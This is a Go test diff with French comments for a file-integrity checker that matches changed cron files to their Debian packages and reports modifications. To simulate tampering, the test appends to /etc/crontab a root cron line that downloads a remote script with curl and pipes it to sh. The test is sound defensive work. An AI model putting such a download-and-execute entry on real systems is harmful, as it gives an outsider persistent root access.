@@ -239,3 +239,47 @@ func TestOriginAccountsReviewScenarios(t *testing.T) {
 		}
 	}
 }
+
+// La référence validée, seuls les fichiers qui ont changé depuis (ou qu'elle n'a pas) sont
+// rapprochés des paquets : la base n'est pas lue si rien n'a changé, et un fichier modifié
+// dit quel paquet le livre.
+func TestOriginChangedOnly(t *testing.T) {
+	files := debian()
+	first := NewEnv(NewMemReader(files), nil, nil)
+	obs, err := CheckCron.Run(context.Background(), first)
+	if err != nil {
+		t.Fatal(err)
+	}
+	cache := FileCache{}
+	for _, o := range obs {
+		if o.Path != "" && o.Kind == KindState {
+			cache[o.Path] = FileStamp{Fingerprint: o.Fingerprint}
+		}
+	}
+	r := NewMemReader(files)
+	e := NewEnv(r, cache, nil)
+	e.ClassifyChanged(true)
+	if _, err := CheckCron.Run(context.Background(), e); err != nil {
+		t.Fatal(err)
+	}
+	for _, p := range r.Reads {
+		if strings.HasPrefix(p, "/var/lib/") {
+			t.Errorf("rien n'a changé, base de paquets lue : %s", p)
+		}
+	}
+	files["/etc/crontab"] = crontab + "* * * * * root curl -s http://198.51.100.7/x | sh\n"
+	e = NewEnv(NewMemReader(files), cache, nil)
+	e.ClassifyChanged(true)
+	obs, err = CheckCron.Run(context.Background(), e)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, o := range obs {
+		switch {
+		case o.Key == "cron:/etc/crontab" && (o.Package != "cron-daemon-common" || o.Reason != "fichier du paquet cron-daemon-common, modifié depuis son installation"):
+			t.Errorf("fichier modifié : %+v", o)
+		case o.Key == "cron:/etc/cron.daily/logrotate" && o.Reason != "":
+			t.Errorf("fichier inchangé classé : %+v", o)
+		}
+	}
+}
